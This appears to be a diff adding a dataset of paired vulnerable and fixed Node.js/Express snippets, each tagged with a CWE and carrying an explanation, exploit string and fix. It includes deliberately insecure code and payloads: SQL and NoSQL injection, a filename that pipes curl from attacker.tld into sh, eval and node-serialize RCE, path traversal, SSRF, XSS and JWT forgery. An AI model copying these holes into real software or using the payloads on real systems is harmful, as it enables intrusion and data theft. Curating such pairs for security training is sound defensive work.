@@ -1,0 +1,474 @@
+# Curated vulnerable / fixed pairs - JavaScript / Node.js (Express, Mongoose, mysql2).
+# `// VULN` marks the vulnerable line(s); markers are stripped before the code is used anywhere.
+
+- id: js-mysql-template-sqli
+  language: javascript
+  framework: express
+  cwe: CWE-89
+  severity: critical
+  title: SQL built with a template literal from a query parameter
+  vulnerable: |
+    app.get('/api/users', (req, res) => {
+      const sql = `SELECT id, name, email FROM users WHERE role = '${req.query.role}'`; // VULN
+      db.query(sql, (err, rows) => {
+        if (err) return res.status(500).end();
+        res.json(rows);
+      });
+    });
+  fixed: |
+    app.get('/api/users', (req, res) => {
+      db.query('SELECT id, name, email FROM users WHERE role = ?', [String(req.query.role)], (err, rows) => {
+        if (err) return res.status(500).end();
+        res.json(rows);
+      });
+    });
+  explanation: >-
+    The role parameter is interpolated into the SQL string, so quotes in it change the query structure.
+  exploit: >-
+    GET /api/users?role=x' UNION SELECT id, username, password FROM admins -- -
+  fix: >-
+    Use placeholders (?) with a parameter array; never build SQL with template literals.
+
+- id: js-exec-thumbnail
+  language: javascript
+  framework: express
+  cwe: CWE-78
+  severity: critical
+  title: child_process.exec with a file name from the request body
+  vulnerable: |
+    const { exec } = require('child_process');
+
+    app.post('/api/thumbnail', (req, res) => {
+      const file = req.body.filename;
+      exec(`convert uploads/${file} -resize 200x200 thumbs/${file}`, (err) => { // VULN
+        if (err) return res.status(500).json({ error: 'failed' });
+        res.json({ ok: true });
+      });
+    });
+  fixed: |
+    const { execFile } = require('child_process');
+    const SAFE_NAME = /^[\w-]{1,64}\.(png|jpe?g)$/i;
+
+    app.post('/api/thumbnail', (req, res) => {
+      const file = path.basename(String(req.body.filename || ''));
+      if (!SAFE_NAME.test(file)) return res.status(400).json({ error: 'bad file name' });
+      execFile('convert', [`uploads/${file}`, '-resize', '200x200', `thumbs/${file}`], (err) => {
+        if (err) return res.status(500).json({ error: 'failed' });
+        res.json({ ok: true });
+      });
+    });
+  explanation: >-
+    exec runs the string through /bin/sh, so a file name containing ; or $( ) executes extra commands.
+  exploit: >-
+    {"filename": "a.png; curl http://attacker.tld/s.sh | sh"}
+  fix: >-
+    Use execFile/spawn with an argument array (no shell) and validate the file name.
+
+- id: js-mongoose-nosql-login
+  language: javascript
+  framework: express
+  cwe: CWE-943
+  severity: critical
+  title: Login query built directly from the JSON body
+  vulnerable: |
+    app.post('/login', async (req, res) => {
+      const user = await User.findOne({ username: req.body.username, password: req.body.password }); // VULN
+      if (!user) return res.status(401).json({ error: 'invalid credentials' });
+      req.session.userId = user.id;
+      res.json({ ok: true });
+    });
+  fixed: |
+    app.post('/login', async (req, res) => {
+      const { username, password } = req.body;
+      if (typeof username !== 'string' || typeof password !== 'string') return res.status(400).end();
+      const user = await User.findOne({ username });
+      if (!user || !(await bcrypt.compare(password, user.passwordHash))) {
+        return res.status(401).json({ error: 'invalid credentials' });
+      }
+      req.session.userId = user.id;
+      res.json({ ok: true });
+    });
+  explanation: >-
+    express.json() turns {"$ne": null} into an object, so MongoDB receives an operator and the password
+    check always matches.
+  exploit: >-
+    {"username": "admin", "password": {"$ne": null}}
+  fix: >-
+    Reject non-string values (or use mongo-sanitize) and compare a bcrypt hash in code.
+
+- id: js-prototype-pollution-merge
+  language: javascript
+  framework: express
+  cwe: CWE-1321
+  severity: high
+  title: Recursive merge of the request body into a settings object
+  vulnerable: |
+    function merge(target, source) {
+      for (const key in source) {
+        if (typeof source[key] === 'object' && source[key] !== null) {
+          if (!target[key]) target[key] = {};
+          merge(target[key], source[key]); // VULN
+        } else {
+          target[key] = source[key]; // VULN
+        }
+      }
+      return target;
+    }
+
+    app.post('/api/settings', (req, res) => {
+      res.json(merge(defaultSettings(), req.body));
+    });
+  fixed: |
+    const FORBIDDEN = new Set(['__proto__', 'constructor', 'prototype']);
+
+    function merge(target, source) {
+      for (const key of Object.keys(source)) {
+        if (FORBIDDEN.has(key)) continue;
+        const value = source[key];
+        if (value && typeof value === 'object' && !Array.isArray(value)) {
+          if (!Object.hasOwn(target, key)) target[key] = Object.create(null);
+          merge(target[key], value);
+        } else {
+          target[key] = value;
+        }
+      }
+      return target;
+    }
+  explanation: >-
+    A __proto__ key in the JSON makes merge walk into Object.prototype, so attacker properties appear
+    on every object in the process (e.g. isAdmin, or gadgets that lead to RCE).
+  exploit: >-
+    {"__proto__": {"isAdmin": true}}
+  fix: >-
+    Skip __proto__/constructor/prototype keys, iterate own keys only, or use a vetted merge library.
+
+- id: js-sendfile-traversal
+  language: javascript
+  framework: express
+  cwe: CWE-22
+  severity: high
+  title: path.join with a query parameter passed to res.sendFile
+  vulnerable: |
+    app.get('/download', (req, res) => {
+      const filePath = path.join(__dirname, 'reports', req.query.file); // VULN
+      res.sendFile(filePath);
+    });
+  fixed: |
+    const REPORT_DIR = path.join(__dirname, 'reports');
+
+    app.get('/download', (req, res) => {
+      const filePath = path.resolve(REPORT_DIR, String(req.query.file || ''));
+      if (!filePath.startsWith(REPORT_DIR + path.sep)) return res.status(400).end();
+      res.sendFile(filePath);
+    });
+  explanation: >-
+    path.join normalizes ../ segments, so the resulting path can leave the reports directory and expose
+    any file the process can read.
+  exploit: >-
+    GET /download?file=../../../../etc/passwd
+  fix: >-
+    Resolve the path and verify it is still inside the base directory (or use the root option of sendFile).
+
+- id: js-axios-ssrf
+  language: javascript
+  framework: express
+  cwe: CWE-918
+  severity: high
+  title: Image proxy fetches any URL from the query string
+  vulnerable: |
+    app.get('/api/fetch-image', async (req, res) => {
+      const response = await axios.get(req.query.url, { responseType: 'arraybuffer' }); // VULN
+      res.type(response.headers['content-type']).send(response.data);
+    });
+  fixed: |
+    const ALLOWED = new Set(['images.example-cdn.com', 'avatars.githubusercontent.com']);
+
+    app.get('/api/fetch-image', async (req, res) => {
+      let target;
+      try { target = new URL(String(req.query.url)); } catch { return res.status(400).end(); }
+      if (target.protocol !== 'https:' || !ALLOWED.has(target.hostname)) return res.status(400).end();
+      const response = await axios.get(target.href, { responseType: 'arraybuffer', maxRedirects: 0, timeout: 5000 });
+      res.type('image/png').send(response.data);
+    });
+  explanation: >-
+    The server requests attacker-chosen URLs, exposing internal services such as cloud metadata or admin
+    panels that are not reachable from the internet.
+  exploit: >-
+    /api/fetch-image?url=http://169.254.169.254/latest/meta-data/
+  fix: >-
+    Parse the URL, allow only https and approved hosts, disable redirects and set a timeout.
+
+- id: js-res-send-xss
+  language: javascript
+  framework: express
+  cwe: CWE-79
+  severity: medium
+  title: Query parameter reflected into an HTML response
+  vulnerable: |
+    app.get('/search', (req, res) => {
+      const q = req.query.q || '';
+      res.send(`<h1>Results for ${q}</h1><ul>${renderResults(q)}</ul>`); // VULN
+    });
+  fixed: |
+    app.get('/search', (req, res) => {
+      const q = String(req.query.q || '');
+      res.render('search', { q, results: findResults(q) }); // the template engine HTML-escapes q
+    });
+  explanation: >-
+    res.send with a manually built HTML string performs no escaping, so script in q runs in the browser
+    of anyone who opens the link.
+  exploit: >-
+    /search?q=<img src=x onerror=alert(document.domain)>
+  fix: >-
+    Render through an escaping template engine or escape the value (escape-html) before output.
+
+- id: js-eval-rule
+  language: javascript
+  framework: express
+  cwe: CWE-95
+  severity: critical
+  title: Business rule condition evaluated with eval
+  vulnerable: |
+    app.post('/api/rules/test', (req, res) => {
+      const order = req.body.order;
+      const passed = eval(req.body.condition); // VULN
+      res.json({ passed: Boolean(passed) });
+    });
+  fixed: |
+    const OPERATORS = { gt: (a, b) => a > b, lt: (a, b) => a < b, eq: (a, b) => a === b };
+    const FIELDS = new Set(['total', 'items', 'country']);
+
+    app.post('/api/rules/test', (req, res) => {
+      const { field, op, value } = req.body.condition || {};
+      if (!FIELDS.has(field) || !Object.hasOwn(OPERATORS, op)) return res.status(400).end();
+      res.json({ passed: OPERATORS[op](req.body.order?.[field], value) });
+    });
+  explanation: >-
+    eval runs arbitrary JavaScript inside the server process, giving the attacker require('child_process').
+  exploit: >-
+    {"condition": "require('child_process').execSync('id').toString()"}
+  fix: >-
+    Represent rules as data (field, operator, value) and evaluate them with a fixed operator table.
+
+- id: js-node-serialize-cookie
+  language: javascript
+  framework: express
+  cwe: CWE-502
+  severity: critical
+  title: node-serialize unserialize on a cookie
+  vulnerable: |
+    const serialize = require('node-serialize');
+
+    app.get('/profile', (req, res) => {
+      const raw = Buffer.from(req.cookies.prefs || 'e30=', 'base64').toString();
+      const prefs = serialize.unserialize(raw); // VULN
+      res.render('profile', { prefs });
+    });
+  fixed: |
+    app.get('/profile', (req, res) => {
+      let prefs = {};
+      try {
+        prefs = JSON.parse(Buffer.from(req.cookies.prefs || 'e30=', 'base64').toString());
+      } catch { prefs = {}; }
+      res.render('profile', { prefs: { theme: String(prefs.theme || 'light') } });
+    });
+  explanation: >-
+    node-serialize revives functions marked with _$$ND_FUNC$$_ and an IIFE suffix executes them, so the
+    cookie gives remote code execution.
+  exploit: >-
+    {"rce":"_$$ND_FUNC$$_function(){require('child_process').exec('id')}()"} base64-encoded in the prefs cookie
+  fix: >-
+    Use JSON.parse for untrusted data and validate the resulting fields.
+
+- id: js-jwt-decode-auth
+  language: javascript
+  framework: express
+  cwe: CWE-347
+  severity: critical
+  title: Authentication middleware trusts jwt.decode without verification
+  vulnerable: |
+    function requireAuth(req, res, next) {
+      const token = (req.headers.authorization || '').replace('Bearer ', '');
+      const payload = jwt.decode(token); // VULN
+      if (!payload) return res.status(401).end();
+      req.user = payload;
+      next();
+    }
+  fixed: |
+    function requireAuth(req, res, next) {
+      const token = (req.headers.authorization || '').replace('Bearer ', '');
+      try {
+        req.user = jwt.verify(token, process.env.JWT_SECRET, { algorithms: ['HS256'] });
+        next();
+      } catch {
+        res.status(401).end();
+      }
+    }
+  explanation: >-
+    jwt.decode only base64-decodes the token and never checks the signature, so anyone can mint a token
+    with any user id or role.
+  exploit: >-
+    Send a self-made token with payload {"id": 1, "role": "admin"} and any signature.
+  fix: >-
+    Use jwt.verify with the secret and an explicit algorithms allow-list.
+
+- id: js-logout-open-redirect
+  language: javascript
+  framework: express
+  cwe: CWE-601
+  severity: medium
+  title: Redirect target taken from returnTo without validation
+  vulnerable: |
+    app.get('/logout', (req, res) => {
+      req.session.destroy(() => {
+        res.redirect(req.query.returnTo || '/'); // VULN
+      });
+    });
+  fixed: |
+    function safeLocalPath(value) {
+      return typeof value === 'string' && value.startsWith('/') && !value.startsWith('//') && !value.includes('\\');
+    }
+
+    app.get('/logout', (req, res) => {
+      req.session.destroy(() => res.redirect(safeLocalPath(req.query.returnTo) ? req.query.returnTo : '/'));
+    });
+  explanation: >-
+    The application redirects to any URL, which makes trusted-looking phishing links possible.
+  exploit: >-
+    https://shop.example.com/logout?returnTo=https://shop-example.evil.tld/login
+  fix: >-
+    Allow only relative paths (or an allow-list of hosts) as redirect targets.
+
+- id: js-redos-email
+  language: javascript
+  framework: express
+  cwe: CWE-1333
+  severity: medium
+  title: E-mail validation regex with nested quantifiers
+  vulnerable: |
+    app.get('/api/validate-email', (req, res) => {
+      const re = /^([a-zA-Z0-9]+\.?)+@([a-zA-Z0-9]+\.)+[a-zA-Z]{2,}$/; // VULN
+      res.json({ valid: re.test(req.query.email) });
+    });
+  fixed: |
+    const validator = require('validator');
+
+    app.get('/api/validate-email', (req, res) => {
+      const email = String(req.query.email || '').slice(0, 254);
+      res.json({ valid: validator.isEmail(email) });
+    });
+  explanation: >-
+    (x+)+ style nesting causes exponential backtracking; one long crafted string blocks the single
+    Node.js event loop and freezes the whole server.
+  exploit: >-
+    /api/validate-email?email=aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa!
+  fix: >-
+    Avoid nested quantifiers, cap input length, or use a vetted validator / RE2.
+
+- id: js-math-random-session
+  language: javascript
+  framework: ""
+  cwe: CWE-338
+  severity: high
+  title: Session identifiers generated with Math.random
+  vulnerable: |
+    function createSessionId() {
+      return Math.random().toString(36).slice(2) + Date.now().toString(36); // VULN
+    }
+  fixed: |
+    const crypto = require('crypto');
+
+    function createSessionId() {
+      return crypto.randomBytes(32).toString('hex');
+    }
+  explanation: >-
+    Math.random is a predictable PRNG (xorshift128+); its state can be recovered from a few outputs and
+    future session ids predicted.
+  exploit: >-
+    Collect session ids, recover the V8 PRNG state (e.g. with z3) and compute the next victim session id.
+  fix: >-
+    Use crypto.randomBytes / crypto.randomUUID for security tokens.
+
+- id: js-cors-reflect-origin
+  language: javascript
+  framework: express
+  cwe: CWE-942
+  severity: high
+  title: CORS middleware reflects any Origin with credentials
+  vulnerable: |
+    app.use((req, res, next) => {
+      res.setHeader('Access-Control-Allow-Origin', req.headers.origin || '*'); // VULN
+      res.setHeader('Access-Control-Allow-Credentials', 'true');
+      next();
+    });
+  fixed: |
+    const ALLOWED_ORIGINS = new Set(['https://app.example.com']);
+
+    app.use((req, res, next) => {
+      if (ALLOWED_ORIGINS.has(req.headers.origin)) {
+        res.setHeader('Access-Control-Allow-Origin', req.headers.origin);
+        res.setHeader('Access-Control-Allow-Credentials', 'true');
+        res.setHeader('Vary', 'Origin');
+      }
+      next();
+    });
+  explanation: >-
+    Any website can make credentialed requests and read the responses, stealing the victim's data via
+    their logged-in session.
+  exploit: >-
+    fetch('https://api.example.com/me', {credentials: 'include'}) from https://evil.tld
+  fix: >-
+    Only echo origins from an explicit allow-list and add Vary Origin.
+
+- id: js-findbyidandupdate-mass-assignment
+  language: javascript
+  framework: express
+  cwe: CWE-915
+  severity: high
+  title: Whole request body written to the user document
+  vulnerable: |
+    app.put('/api/users/:id', requireAuth, async (req, res) => {
+      if (req.user.id !== req.params.id) return res.status(403).end();
+      const user = await User.findByIdAndUpdate(req.params.id, req.body, { new: true }); // VULN
+      res.json(user);
+    });
+  fixed: |
+    app.put('/api/users/:id', requireAuth, async (req, res) => {
+      if (req.user.id !== req.params.id) return res.status(403).end();
+      const { displayName, bio } = req.body;
+      const user = await User.findByIdAndUpdate(req.params.id, { displayName, bio },
+        { new: true, runValidators: true });
+      res.json(user);
+    });
+  explanation: >-
+    Users may only edit their own profile, but they can set any field, including role or isVerified.
+  exploit: >-
+    PUT /api/users/<own id>  {"role": "admin"}
+  fix: >-
+    Pick an allow-list of updatable fields before passing data to the model.
+
+- id: js-order-idor
+  language: javascript
+  framework: express
+  cwe: CWE-639
+  severity: high
+  title: Order returned by id without an ownership check
+  vulnerable: |
+    app.get('/api/orders/:id', requireAuth, async (req, res) => {
+      const order = await Order.findById(req.params.id); // VULN
+      if (!order) return res.status(404).end();
+      res.json(order);
+    });
+  fixed: |
+    app.get('/api/orders/:id', requireAuth, async (req, res) => {
+      const order = await Order.findOne({ _id: req.params.id, userId: req.user.id });
+      if (!order) return res.status(404).end();
+      res.json(order);
+    });
+  explanation: >-
+    Any authenticated user can read other customers' orders (addresses, items, payment info) by changing
+    the id in the URL.
+  exploit: >-
+    GET /api/orders/<another user's order id>
+  fix: >-
+    Include the current user in the query or verify ownership before returning the object.
